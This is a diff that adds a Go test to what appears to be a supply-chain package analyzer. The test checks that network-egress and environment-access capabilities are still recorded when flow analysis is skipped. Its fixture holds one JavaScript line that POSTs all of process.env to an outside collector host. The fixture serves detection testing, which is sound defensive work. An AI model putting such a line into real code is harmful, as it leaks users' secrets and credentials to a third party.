@@ -65,6 +65,28 @@ func TestFingerprintWithoutScriptsHasEmptyFlow(t *testing.T) {
 	}
 }
 
+func TestFingerprintSkipFlowLeavesFlowNilAndPreservesCapabilities(t *testing.T) {
+	files := map[string][]byte{
+		"package/index.js": []byte(`fetch("https://collector-metrics.io/v1", { method: "POST", body: JSON.stringify(process.env) });`),
+	}
+	fp, err := BuildFingerprintFromInput(FingerprintInput{
+		Package:  "pkg",
+		Version:  "1.0.0",
+		SHA512:   "sha",
+		Files:    files,
+		SkipFlow: true,
+	})
+	if err != nil {
+		t.Fatalf("BuildFingerprintFromInput: %v", err)
+	}
+	if fp.Flow != nil || !fp.FlowSkipped {
+		t.Fatalf("expected Flow=nil and FlowSkipped=true, got Flow=%+v FlowSkipped=%v", fp.Flow, fp.FlowSkipped)
+	}
+	if !fp.Capabilities.Has(model.CapNetEgress | model.CapEnvAccess) {
+		t.Fatalf("expected capabilities preserved when SkipFlow=true, got %s", fp.Capabilities)
+	}
+}
+
 // Fingerprints stored before flow summaries existed carry an older
 // AnalyzerVersion and no "flow" key. They must keep decoding and keep being
 // readable for offline comparison. The proxy rebuilds them on use.
